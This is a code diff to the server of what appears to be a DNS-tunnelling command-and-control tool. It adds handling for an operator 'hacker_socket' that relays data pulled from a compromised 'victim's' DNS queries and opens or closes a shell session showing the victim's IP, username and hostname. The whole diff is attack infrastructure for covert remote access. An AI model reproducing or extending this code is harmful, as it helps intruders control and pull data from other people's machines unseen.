@@ -8,7 +8,9 @@ import logging
 class QueriesManager:
 
     victims: dict[str, Victim]
+    current_victim: Victim = None
     s: socket
+    hacker_socket: socket = None
     max_paquet_size: int = 65527
 
     def __init__(self) -> None:
@@ -28,6 +30,8 @@ class QueriesManager:
             dnsquery = DNSQuery(data)
             if dnsquery.isHelloQuery():
                 self.victims[host] = Victim(host, port)
+            if self.current_victim and host == self.current_victim.ip_adress:
+                self.hacker_socket.send(dnsquery.extractPayload().encode())
             response = self.victims[host].getResponse(dnsquery)
             self.s.sendto(response, (host, port))
 
@@ -41,3 +45,16 @@ class QueriesManager:
                 self.victims.values(),
             )
         )
+
+    def adminInterfaceConnection(self, ip: str, hacker_socket: socket) -> None:
+        assert ip in self.victims.keys()
+        self.current_victim = self.victims[ip]
+        self.hacker_socket = hacker_socket
+        self.hacker_socket.send(f"You are now connected to the victim:\n".encode())
+        self.hacker_socket.send(f"IP: {self.current_victim.ip_adress}, Port: {self.current_victim.port}, Username: {self.current_victim.username}, Hostname: {self.current_victim.hostname}\n".encode())
+        self.hacker_socket.send(f"You can close the shell with the command:\n    closeshell\n".encode())
+        
+    def closeAdminInterfaceConnection(self,) -> None:
+        self.current_victim = None
+        self.hacker_socket.send(f"You are now disconnected to the victim.\n".encode())
+        self.hacker_socket = None
